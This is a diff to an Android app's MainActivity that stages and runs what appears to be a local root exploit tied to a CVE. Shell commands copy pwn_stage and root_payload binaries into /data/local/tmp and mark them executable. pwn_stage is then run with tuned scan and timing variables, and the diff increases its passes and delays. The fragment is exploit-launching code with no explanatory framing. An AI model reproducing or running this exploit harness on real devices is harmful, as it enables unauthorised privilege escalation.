@@ -10605,7 +10605,7 @@ public class MainActivity extends Activity {
                                 });
                                 attempted = true;
                                 String pgsPrep = Shell.exec(
-                                        "cp /data/local/tmp/cve143204/pwn_stage /data/local/tmp/pwn_stage"
+                                        "cp /data/local/tmp/cve143204/pwn_stage_c24t2 /data/local/tmp/pwn_stage"
                                         + " && cp /data/local/tmp/cve143204/root_payload /data/local/tmp/root_payload"
                                         + " && chmod 755 /data/local/tmp/pwn_stage /data/local/tmp/root_payload"
                                         + " && rm -f /data/local/tmp/pwn_opts /data/local/tmp/pwn_auto.log"
@@ -10618,7 +10618,7 @@ public class MainActivity extends Activity {
                                 }
                                 // Keep the ADB shell stream OPEN while pwn_stage runs:
                                 // backgrounding it with "&" made adbd/the stream close kill it.
-                                final String pwnRun = "cd /data/local/tmp && umask 000 && env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ./pwn_stage > pwn_auto.log 2>&1";
+                                final String pwnRun = "cd /data/local/tmp && umask 000 && env REBIRTH_SCAN=1 REBIRTH_TIMING=1 REBIRTH_DELAYS=48 REBIRTH_SCAN_PASSES=128 ./pwn_stage > pwn_auto.log 2>&1";
                                 Thread pwnRunner = new Thread(new Runnable() {
                                     public void run() {
                                         Shell.exec(pwnRun, 600000L);
